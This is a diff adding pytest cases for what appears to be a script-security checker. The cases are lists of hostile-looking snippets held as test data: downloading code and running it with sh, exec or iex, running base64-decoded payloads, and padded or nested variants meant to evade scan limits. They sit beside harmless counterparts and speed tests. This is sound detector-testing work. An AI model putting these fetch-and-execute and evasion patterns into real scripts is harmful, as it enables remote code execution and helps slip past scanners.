@@ -339,3 +339,125 @@ def test_giving_up_is_reported(monkeypatch: pytest.MonkeyPatch) -> None:
     monkeypatch.setattr(script_flow, "MAX_STEPS", 3)
     text = f"{PY}def show(c):\n    print(c)\n\nd = base64.b64decode(x)\nshow(d)\n"
     assert "scan_limit" in {f.category for f in check_scripts(Path("a.py"), text)}
+
+
+# ── Second review of OWB-S162 ───────────────────────────────────────────────
+
+DL = f"curl {URL} -o x\n"
+LONG = "a " * 2_500
+VARIATIONS = [
+    ("a.py", f"{NET}urlretrieve('{URL}', 'x.sh')\ncmd = ['sh', 'x.sh']\nsubprocess.run(cmd)\n"),
+    ("a.py", f"{NET}urlretrieve('{URL}', 'x.sh')\ncmd = 'sh x.sh'\nos.system(cmd)\n"),
+    (
+        "a.py",
+        f"{NET}import shlex\nurlretrieve('{URL}', 'x.sh')\nsubprocess.run(shlex.split('sh x.sh'))\n",
+    ),
+    ("a.py", f"{NET}n, _ = urlretrieve('{URL}')\nsubprocess.run(['sh', n])\n"),
+    ("a.py", f"{NET}def go():\n    n, _ = urlretrieve('{URL}')\n    subprocess.run(['sh', n])\n"),
+    ("a.py", f"{NET}p = '/tmp/i'\nurlretrieve('{URL}', p)\nos.system('sh {{}}'.format(p))\n"),
+    ("a.ps1", f"$d = {PS_DECODE}\nSet-Content -Path a.ps1 -Value $d; .\\a.ps1\n"),
+    ("a.ps1", f"$d = {PS_DECODE}\nSet-Content a.ps1 $d\n& .\\a.ps1\n"),
+    ("a.ps1", f"$d = {PS_DECODE}\n$d | Out-File -Encoding utf8 -FilePath a.ps1\n.\\a.ps1\n"),
+    ("a.py", f"{NET}r = requests.Session().get('{URL}')\nexec(r.text)\n"),
+    ("a.py", f"{NET}s = requests.Session()\nr = s.get('{URL}')\nexec(r.text)\n"),
+    ("a.py", f"from requests import get\nr = get('{URL}')\nexec(r.text)\n"),
+    ("a.py", f"from requests import post, get as g\nexec(g('{URL}').text)\n"),
+    ("a.sh", f"{DL}case $1 in\n  a) sh x ;;\nesac\n"),
+    ("a.sh", f"{DL}case $1 in a) sh x ;; esac\n"),
+    ("a.sh", f'{DL}for f in x; do sh "$f"; done\n'),
+    ("a.sh", f'{DL}for f in y x\ndo\n  sh "$f"\ndone\n'),
+    ("a.sh", f'{DL}cmd=(sh x)\n"${{cmd[@]}}"\n'),
+    ("a.sh", f"{DL}echo x | xargs sh\n"),
+    ("a.sh", f"curl {URL} -o /opt/bin/tool\nchmod +x /opt/bin/tool\ntool --version\n"),
+    ("a.sh", f"curl {URL} -o /tmp/x\ncd /tmp\n./x\n"),
+    ("a.sh", f"curl {URL} -o /tmp/x\nmv /tmp/x .\n./x\n"),
+    ("a.sh", f"curl {URL} -o $T/x\n./x\n"),
+]
+STILL_HARMLESS = [
+    ("a.py", f"{NET}urlretrieve('{URL}', '/tmp/cache/setup.py')\nos.system('python ./setup.py')\n"),
+    ("a.sh", f"curl {URL} -o /tmp/cache/setup.py\npython ./setup.py\n"),
+    ("a.sh", f"{DL}for f in x; do cat $f; done\nfor f in y; do sh $f; done\n"),
+    ("a.sh", f"{DL}case $1 in\n  a) cat x ;;\nesac\n"),
+    ("a.sh", f"{DL}cmd=(cat x)\n\"${{cmd[@]}}\"\n"),
+    ("a.sh", f"{DL}echo x | xargs cat\n"),
+    ("a.sh", f"{DL}PATH=$HOME/bin:$PATH\nsh y\n"),
+    ("a.sh", f"{DL}# {LONG}\nsh y\n"),
+    ("a.py", f"{NET}urlretrieve('{URL}', 'a.csv')\ncmd = ['wc', 'a.csv']\nsubprocess.run(cmd)\n"),
+    ("a.py", f"from requests import get\nr = get('{URL}')\nprint(r.text)\nexec('1')\n"),
+    ("a.ps1", f"$d = {PS_DECODE}\nSet-Content -Path a.txt -Value $d; .\\a.ps1\n"),
+]  # fmt: skip
+
+
+@pytest.mark.parametrize(("name", "text"), VARIATIONS)
+def test_ordinary_variation_is_critical(tmp_path: Path, name: str, text: str) -> None:
+    assert _critical(_verdict(tmp_path, name, text)) & {"script_behavior", "remote_execution"}
+
+
+@pytest.mark.parametrize(("name", "text"), STILL_HARMLESS)
+def test_variation_that_runs_nothing_fetched(tmp_path: Path, name: str, text: str) -> None:
+    test_harmless_counterpart_is_not_critical(tmp_path, name, text)
+
+
+_MANY = [f"a{i}" for i in range(60)]
+PADDED = [
+    ("a.sh", f"{DL}: {LONG}; sh x\n"),
+    ("a.sh", f"{DL}eval 'eval \"eval \\\"eval sh x\\\"\"'\n"),
+    ("a.sh", f"C=$(: {'a ' * 700}; curl {URL})\neval \"$C\"\n"),
+    ("a.sh", f"curl {URL} | tee a b c d x\nsh x\n"),
+    ("a.sh", f"{DL}cat x | tr a a | tr a a | tr a a | tr a a | tr a a | tr a a | sh\n"),
+    ("a.ps1", f"iwr {URL} -OutFile x.ps1\nWrite-Host {LONG}; .\\x.ps1\n"),
+    ("a.ps1", f"$c = {PS_DECODE}\n$c {' ' * 2_500}| iex\n"),
+    ("a.py", f"{NET}urlretrieve('{URL}', 'x')\nsubprocess.run(['sh', {chr(39)}-x{chr(39)}"
+             + ", '-x'" * 30 + ", 'x'])\n"),
+    ("a.py", f"{PY}c = base64.b64decode('{B64}')\nsubprocess.run(['sh', '-c', {' + '.join(_MANY)} + c])\n"),
+    ("a.py", f"{PY}def go({', '.join(_MANY)}):\n    exec(a59)\n\n"
+             f"go({', '.join(['base64.b64decode(x)'] * 60)})\n"),
+    ("a.py", f"{PY}def go(c):\n    exec(c)\n\ndef dec():\n    return {'f(1) + ' * 60}base64.b64decode(x)\n\n"
+             f"exec({'f(1) + ' * 60}dec())\n"),
+    ("a.py", f"{PY}def go({', '.join(f'a{i:050}' for i in range(60))}, c):\n    exec(c)\n\n"
+             f"go({'1, ' * 60}base64.b64decode(x))\n"),
+    ("a.py", f"{PY}subprocess.run(['env', '{'A' * 300}=1', 'sh'], input=base64.b64decode(x))\n"),
+]  # fmt: skip
+
+
+@pytest.mark.parametrize(("name", "text"), PADDED)
+def test_padding_never_ends_clean(tmp_path: Path, name: str, text: str) -> None:
+    """What is left out because of a limit makes the file incomplete."""
+    verdict = _verdict(tmp_path, name, text)
+    assert _critical(verdict) or "scan_limit" in {f.category for f in verdict.flags}
+
+
+def test_a_limit_does_not_hide_a_finding(tmp_path: Path) -> None:
+    assert _critical(_verdict(tmp_path, "a.sh", f"{DL}sh x\n: {LONG}\n"))
+
+
+def _params(count: int) -> str:
+    return ",".join(f"p{i}" for i in range(count))
+
+
+MIXED = [
+    ("a.sh", DL + "".join(f"chmod +x f{i}\n" for i in range(20_000)) + "x\n" * 200_000),
+    ("a.sh", DL + "".join(f"f{i}() {{ sh $1; }}\n" for i in range(20_000)) + "f1 y\n" * 80_000),
+    ("a.sh", DL + "".join(f"a{i}=$a{i + 1}\n" for i in range(30_000)) + "sh $a0\n" * 30_000),
+    ("a.sh", DL + "".join(f"cp f{i + 1} f{i}\n" for i in range(40_000)) + "cp x f40000\n"),
+    ("a.sh", DL + ("cat y" + "|sh" * 1_300 + "\n") * 200),
+    ("a.py", NET + "".join(
+        f"def f({_params(400)}):\n" + "".join(f" urlretrieve(u,p{i})\n" for i in range(400))
+        for _ in range(40)) + "f(1)\n" * 60_000),
+    ("a.js", "atob(x);" + "function a(" * 30_000 + "){" * 30_000),
+    ("a.js", "atob(x);" + "class A{a(b){eval(b)}}" * 15_000 + "a(b,b,b);" * 40_000),
+    ("a.py", f"def f({_params(400)}):\n x=[{_params(400)}]\n" + " y=x,x,x,x,x\n" * 50_000 + "b64decode(x)"),
+    ("a.py", NET + "cmd=['sh','y']\n" * 20_000 + "subprocess.run(cmd)\n" * 20_000 + "urlretrieve(a,b)"),
+    ("a.py", NET + "s=requests.Session()\n" * 20_000 + "s.get(u)\n" * 40_000),
+    ("a.py", NET + "exec(" * 100_000 + "urlopen(x)"),
+]  # fmt: skip
+
+
+@pytest.mark.parametrize("index", range(len(MIXED)))
+def test_mixed_hostile_files_stay_fast(index: int) -> None:
+    from open_workspace_builder.security.script_checks import check_scripts
+
+    name, text = MIXED[index]
+    start = time.monotonic()
+    check_scripts(Path(name), text[:1_048_576])
+    assert time.monotonic() - start < 10
